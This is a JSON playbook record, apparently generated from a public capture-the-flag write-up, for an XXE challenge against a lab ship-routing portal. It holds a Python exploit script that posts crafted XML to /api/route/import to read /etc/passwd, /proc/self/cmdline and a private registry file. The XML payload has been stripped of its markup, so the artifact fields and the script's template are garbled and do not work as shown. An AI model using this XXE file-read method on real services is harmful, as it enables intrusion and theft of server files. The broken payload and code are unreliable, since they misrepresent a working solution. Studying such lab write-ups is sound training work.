@@ -1,0 +1,195 @@
+{
+  "id": "dazbot13-boopt-hackerlab-benin-2026-wu-fd48c0c7ebfd",
+  "technique_id": "TECH-53FC8CCEBABF0983",
+  "name": "Sail Away : Q2 · Flow in (150 pts)",
+  "category": "web",
+  "schema_category": "web_exploitation",
+  "subcategory": "xxe",
+  "platform": "Hackerlab Benin 2026 Wu",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "Le portail Citadel VTS accepte des routes au format RTZ (XML). Le parser est vulnérable à XXE → lecture de fichiers locaux → registre privé des navires → itinéraire + flag. Flag : <REDACTED_FLAG>",
+  "concept": "Le portail Citadel VTS accepte des routes au format RTZ (XML). Le parser est vulnérable à XXE → lecture de fichiers locaux → registre privé des navires → itinéraire + flag. Flag : <REDACTED_FLAG>",
+  "objective": "Reproduce the documented solution for Sail Away : Q2 · Flow in (150 pts) and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Exploit XXE",
+    "Script complet",
+    "Script complet (command 2)"
+  ],
+  "flag_method": {
+    "method": "The write-up states: FLAG : {ravn['clearance']}\")",
+    "location": "solution text",
+    "format": "HLB2026{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "DazBot13-boopt/hackerlab-benin-2026-wu",
+    "url": "https://github.com/DazBot13-boopt/hackerlab-benin-2026-wu/blob/facce28709e521f4750037cadaaef9d6356eb723/sail-away/02-flow-in.md",
+    "author": "DazBot13-boopt",
+    "license": "not stated",
+    "path": "sail-away/02-flow-in.md",
+    "commit": "facce28709e521f4750037cadaaef9d6356eb723",
+    "retrieved_at": "2026-11-27T13:03:49.571209+00:00",
+    "content_sha256": "7cfd189b8541023aaff7ec05b44ddff9e7cd17453559caf12209989bace9537f",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "c12d88f4a0885448e55c382950efac09ac93444d48e320aeeda2a3d308c99257",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/DazBot13-boopt/hackerlab-benin-2026-wu/blob/facce28709e521f4750037cadaaef9d6356eb723/sail-away/02-flow-in.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/DazBot13-boopt/hackerlab-benin-2026-wu/blob/facce28709e521f4750037cadaaef9d6356eb723/sail-away/02-flow-in.md"
+  ],
+  "source_repository": "DazBot13-boopt/hackerlab-benin-2026-wu",
+  "author": "DazBot13-boopt",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-27T13:03:49.571251+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Sail Away : Q2 · Flow in (150 pts)",
+      "xxe",
+      "Hackerlab Benin 2026 Wu"
+    ],
+    "services": [
+      "http"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "exploit-xxe",
+      "phase": "exploitation",
+      "title": "Exploit XXE",
+      "action": "L'endpoint /api/route/import ingère un fichier RTZ (XML). Pas de filtrage sur les entités externes : La réponse renvoie le contenu du fichier dans le champ note.\n\nDocumented artifact:\n\n]>\n\n  \n  \n    \n  \n  \n    &xxe;",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "xml",
+      "tool": "",
+      "expected": "",
+      "next_step": "Script complet",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "script-complet",
+      "phase": "analysis",
+      "title": "Script complet",
+      "action": "Sortie :",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import json, urllib.request\n\nBASE = \"http://172.28.X.2:8080\"\n\nRTZ = ('\\n'\n       ']>\\n'\n       ''\n       ''\n       ''\n       '&xxe;')\n\ndef xxe_read(path):\n    body = RTZ.format(path=path).encode()\n    req = urllib.request.Request(BASE + \"/api/route/import\", data=body,\n                                 headers={\"Content-Type\": \"application/xml\"})\n    return json.loads(urllib.request.urlopen(req, timeout=20).read())\n\n# 1. prouver le XXE\nassert \"root:x:0:0\" in xxe_read(\"/etc/passwd\").get(\"note\", \"\")\n\n# 2. tenter de trouver le chemin du registre privé via /proc\nreg = \"/srv/vts/data/private_vessels.json\"\ntry:\n    dbg = xxe_read(\"/proc/self/cmdline\").get(\"debug\") or {}\n    if dbg.get(\"registry\"):\n        reg = dbg[\"registry\"]\nexcept Exception:\n    pass\n\n# 3. lire le registre et sortir la fiche du RAVN\ndata = json.loads(xxe_read(reg)[\"note\"])\nravn = next(v for v in data[\"vessels\"] if v.get(\"id\") == \"ravn\")\nv = ravn[\"voyage\"]\nprint(f\"Route: {v['from']} → {v['to']} via {v['via']} (ETA écluse {v['etaLock']})\")\nprint(f\"FLAG : {ravn['clearance']}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "script-complet-command-2",
+      "phase": "analysis",
+      "title": "Script complet (command 2)",
+      "action": "Sortie :\n\nDocumented artifact:\nRoute: Citadel (TV CTD) → Norhavn (NV HVN) via Écluse Est (Östersluss) (ETA écluse 23:40Z)\nFLAG : <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "exploit-xxe",
+      "phase": "exploitation",
+      "title": "Exploit XXE",
+      "action": "L'endpoint /api/route/import ingère un fichier RTZ (XML). Pas de filtrage sur les entités externes : La réponse renvoie le contenu du fichier dans le champ note.\n\nDocumented artifact:\n\n]>\n\n  \n  \n    \n  \n  \n    &xxe;",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "xml",
+      "tool": "",
+      "expected": "",
+      "next_step": "Script complet",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "script-complet",
+      "phase": "analysis",
+      "title": "Script complet",
+      "action": "Sortie :",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "import json, urllib.request\n\nBASE = \"http://172.28.X.2:8080\"\n\nRTZ = ('\\n'\n       ']>\\n'\n       ''\n       ''\n       ''\n       '&xxe;')\n\ndef xxe_read(path):\n    body = RTZ.format(path=path).encode()\n    req = urllib.request.Request(BASE + \"/api/route/import\", data=body,\n                                 headers={\"Content-Type\": \"application/xml\"})\n    return json.loads(urllib.request.urlopen(req, timeout=20).read())\n\n# 1. prouver le XXE\nassert \"root:x:0:0\" in xxe_read(\"/etc/passwd\").get(\"note\", \"\")\n\n# 2. tenter de trouver le chemin du registre privé via /proc\nreg = \"/srv/vts/data/private_vessels.json\"\ntry:\n    dbg = xxe_read(\"/proc/self/cmdline\").get(\"debug\") or {}\n    if dbg.get(\"registry\"):\n        reg = dbg[\"registry\"]\nexcept Exception:\n    pass\n\n# 3. lire le registre et sortir la fiche du RAVN\ndata = json.loads(xxe_read(reg)[\"note\"])\nravn = next(v for v in data[\"vessels\"] if v.get(\"id\") == \"ravn\")\nv = ravn[\"voyage\"]\nprint(f\"Route: {v['from']} → {v['to']} via {v['via']} (ETA écluse {v['etaLock']})\")\nprint(f\"FLAG : {ravn['clearance']}\")",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "script-complet-command-2",
+      "phase": "analysis",
+      "title": "Script complet (command 2)",
+      "action": "Sortie :\n\nDocumented artifact:\nRoute: Citadel (TV CTD) → Norhavn (NV HVN) via Écluse Est (Östersluss) (ETA écluse 23:40Z)\nFLAG : <REDACTED_FLAG>",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-27T13:03:51.112057+00:00",
+  "updated_at": "2026-11-27T13:03:51.112075+00:00"
+}
